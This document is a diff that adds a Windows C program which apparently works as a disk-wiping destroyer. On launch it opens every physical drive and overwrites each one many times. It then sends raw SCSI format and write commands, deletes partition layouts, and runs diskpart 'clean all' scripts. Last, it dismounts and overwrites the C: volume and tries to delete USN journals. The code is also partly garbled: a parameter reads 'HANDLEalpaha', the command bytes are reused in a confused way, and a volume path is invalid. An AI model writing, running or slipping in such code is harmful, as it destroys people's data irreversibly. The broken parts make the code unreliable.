@@ -1,0 +1,178 @@
+#include <windows.h>
+#include <winioctl.h>
+
+typedef NTSTATUS (NTAPI *fnNtOpenFile)(PHANDLE, ACCESS_MASK, PVOID, PVOID, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *fnNtWriteFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PLARGE_INTEGER, PVOID);
+typedef NTSTATUS (NTAPI *fnNtClose)(HANDLEalpaha);
+typedef NTSTATUS (NTAPI *fnNtDeviceIoControlFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PVOID, ULONG);
+
+fnNtOpenFile pNOF;
+fnNtWriteFile pNWF;
+fnNtClose pNC;
+fnNtDeviceIoControlFile pNDIC;
+
+void ScsiCommand(HANDLE h, BYTE* cdb, int cdbLen, BYTE* data, int dataLen, int write) {
+    DWORD ret;
+    SCSI_PASS_THROUGH_DIRECT sptd;
+    memset(&sptd, 0, sizeof(sptd));
+    sptd.Length = sizeof(sptd);
+    sptd.CdbLength = cdbLen;
+    sptd.DataIn = write ? SCSI_IOCTL_DATA_OUT : SCSI_IOCTL_DATA_IN;
+    sptd.DataTransferLength = dataLen;
+    sptd.DataBuffer = data;
+    sptd.TimeOutValue = 60;
+    memcpy(sptd.Cdb, cdb, cdbLen);
+    DeviceIoControl(h, IOCTL_SCSI_PASS_THROUGH_DIRECT, &sptd, sizeof(sptd), &sptd, sizeof(sptd), &ret, NULL);
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNOF = (fnNtOpenFile)GetProcAddress(ntdll, "NtOpenFile");
+    pNWF = (fnNtWriteFile)GetProcAddress(ntdll, "NtWriteFile");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    pNDIC = (fnNtDeviceIoControlFile)GetProcAddress(ntdll, "NtDeviceIoControlFile");
+    
+    HANDLE hDevices[16];
+    int numDevices = 0;
+    for (int i = 0; i < 16; i++) {
+        char path[64];
+        snprintf(path, 64, "\\\\.\\PhysicalDrive%d", i);
+        HANDLE h = CreateFileA(path, GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+        if (h != INVALID_HANDLE_VALUE) hDevices[numDevices++] = h;
+    }
+    
+    for (int d = 0; d < numDevices; d++) {
+        HANDLE h = hDevices[d];
+        DWORD written;
+        
+        DISK_GEOMETRY geom;
+        DeviceIoControl(h, IOCTL_DISK_GET_DRIVE_GEOMETRY, NULL, 0, &geom, sizeof(geom), &written, NULL);
+        DWORD64 totalSectors = geom.Cylinders.QuadPart * geom.TracksPerCylinder * geom.SectorsPerTrack;
+        DWORD64 totalBytes = totalSectors * geom.BytesPerSector;
+        
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 4194304, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        
+        memset(buf, 0xFF, 4194304);
+        for (int pass = 0; pass < 10; pass++) {
+            SetFilePointer(h, 0, NULL, FILE_BEGIN);
+            DWORD64 pos = 0;
+            while (pos < totalBytes) {
+                WriteFile(h, buf, 4194304, &written, NULL);
+                pos += written;
+            }
+        }
+        
+        memset(buf, 0x00, 4194304);
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        DWORD64 pos2 = 0;
+        while (pos2 < totalBytes) {
+            WriteFile(h, buf, 4194304, &written, NULL);
+            pos2 += written;
+        }
+        
+        for (int pass = 0; pass < 5; pass++) {
+            for (int i = 0; i < 256; i++) {
+                memset(buf, i, 4194304);
+                SetFilePointer(h, 0, NULL, FILE_BEGIN);
+                WriteFile(h, buf, 4194304, &written, NULL);
+            }
+        }
+        
+        BYTE cdb[10];
+        memset(cdb, 0, 10);
+        cdb[0] = 0x2A;
+        cdb[8] = 0x08;
+        for (DWORD64 sec = 0; sec < totalSectors; sec += 65536) {
+            cdb[2] = (BYTE)(sec >> 24);
+            cdb[3] = (BYTE)(sec >> 16);
+            cdb[4] = (BYTE)(sec >> 8);
+            cdb[5] = (BYTE)(sec);
+            ScsiCommand(h, cdb, 10, buf, 512, 1);
+        }
+        
+        cdb[0] = 0x1B;
+        cdb[1] = 0x01;
+        ScsiCommand(h, cdb, 10, NULL, 0, 1);
+        
+        cdb[0] = 0x01;
+        ScsiCommand(h, cdb, 10, NULL, 0, 1);
+        
+        cdb[0] = 0x03;
+        ScsiCommand(h, cdb, 10, NULL, 0, 1);
+        
+        cdb[0] = 0x15;
+        cdb[4] = 0x10;
+        ScsiCommand(h, cdb, 10, NULL, 0, 1);
+        
+        cdb[0] = 0x04;
+        cdb[1] = 0x00;
+        ScsiCommand(h, cdb, 10, NULL, 0, 1);
+        
+        cdb[0] = 0x35;
+        cdb[1] = 0x02;
+        ScsiCommand(h, cdb, 10, NULL, 0, 1);
+        
+        memset(buf, 0x00, 512);
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        for (int i = 0; i < 1024; i++) {
+            WriteFile(h, buf, 512, &written, NULL);
+        }
+        
+        memset(buf, 0xDE, 512);
+        for (int i = 0; i < 100000; i++) {
+            SetFilePointer(h, i * 512, NULL, FILE_BEGIN);
+            WriteFile(h, buf, 512, &written, NULL);
+        }
+        
+        VirtualFree(buf, 0, MEM_RELEASE);
+        
+        DeviceIoControl(h, IOCTL_DISK_DELETE_DRIVE_LAYOUT, NULL, 0, NULL, 0, &written, NULL);
+        DeviceIoControl(h, IOCTL_DISK_UPDATE_PROPERTIES, NULL, 0, NULL, 0, &written, NULL);
+        DeviceIoControl(h, IOCTL_STORAGE_BREAK_RESERVATION, NULL, 0, NULL, 0, &written, NULL);
+        
+        DWORD ret;
+        STORAGE_HOTPLUG_INFO shi;
+        memset(&shi, 0, sizeof(shi));
+        shi.MediaRemovable = 1;
+        shi.DeviceHotplug = 0;
+        DeviceIoControl(h, IOCTL_STORAGE_SET_HOTPLUG_INFO, &shi, sizeof(shi), NULL, 0, &ret, NULL);
+        
+        CloseHandle(h);
+    }
+    
+    int disksFound = numDevices;
+    char cmd[256];
+    for (int i = 0; i < disksFound; i++) {
+        snprintf(cmd, 256, "echo sel disk %d > raidkill.txt && echo offline disk >> raidkill.txt && echo online disk >> raidkill.txt && echo clean all >> raidkill.txt && echo convert dynamic >> raidkill.txt && echo convert basic >> raidkill.txt && diskpart /s raidkill.txt > nul 2>&1", i);
+        system(cmd);
+    }
+    
+    HANDLE hVol = CreateFileA("\\\\.\\C:", 0, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hVol != INVALID_HANDLE_VALUE) {
+        DeviceIoControl(hVol, FSCTL_LOCK_VOLUME, NULL, 0, NULL, 0, &written, NULL);
+        DeviceIoControl(hVol, FSCTL_DISMOUNT_VOLUME, NULL, 0, NULL, 0, &written, NULL);
+        BYTE* volbuf = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(volbuf, 0xDE, 65536);
+        for (int i = 0; i < 1000000; i++) {
+            SetFilePointer(hVol, i * 65536, NULL, FILE_BEGIN);
+            WriteFile(hVol, volbuf, 65536, &written, NULL);
+        }
+        VirtualFree(volbuf, 0, MEM_RELEASE);
+        CloseHandle(hVol);
+    }
+    
+    HANDLE hAllVols = CreateFileA("\\\\.\\*", 0, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hAllVols != INVALID_HANDLE_VALUE) {
+        BYTE* mb = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        DWORD ret;
+        while (DeviceIoControl(hAllVols, FSCTL_ENUM_USN_DATA, NULL, 0, mb, 65536, &ret, NULL)) {
+            DeviceIoControl(hAllVols, FSCTL_DELETE_USN_JOURNAL, NULL, 0, NULL, 0, &ret, NULL);
+        }
+        VirtualFree(mb, 0, MEM_RELEASE);
+        CloseHandle(hAllVols);
+    }
+    
+    for (int i = 0; i < numDevices; i++) CloseHandle(hDevices[i]);
+    
+    return 0;
+}
